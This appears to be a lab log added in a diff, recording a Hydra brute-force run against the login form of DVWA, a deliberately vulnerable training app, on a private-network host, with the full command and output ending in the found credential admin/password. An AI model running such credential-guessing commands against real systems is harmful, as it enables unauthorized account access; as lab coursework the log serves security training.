@@ -1,0 +1,23 @@
+# Cenário B — Força bruta no formulário web do DVWA (nível Low) com Hydra
+# Comando:
+#   hydra -l admin -P wordlists/passwords.txt 192.168.41.129 \
+#     http-get-form "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:\
+#     H=Cookie\: PHPSESSID=<PHPSESSID>; security=low:Username and/or password incorrect." -V
+
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+[INFORMATION] escape sequence \: detected in module option, no parameter verification is performed.
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-27 10:45:39
+[DATA] max 8 tasks per 1 server, overall 8 tasks, 8 login tries (l:1/p:8), ~1 try per task
+[DATA] attacking http-get-form://192.168.41.129:80/dvwa/vulnerabilities/brute/
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "password" - 1 of 8 [child 0] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "123456" - 2 of 8 [child 1] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "admin" - 3 of 8 [child 2] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "msfadmin" - 4 of 8 [child 3] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "root" - 5 of 8 [child 4] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "toor" - 6 of 8 [child 5] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "service" - 7 of 8 [child 6] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "admin" - pass "123456789" - 8 of 8 [child 7] (0/0)
+[80][http-get-form] host: 192.168.41.129   login: admin   password: password
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-27 10:45:40
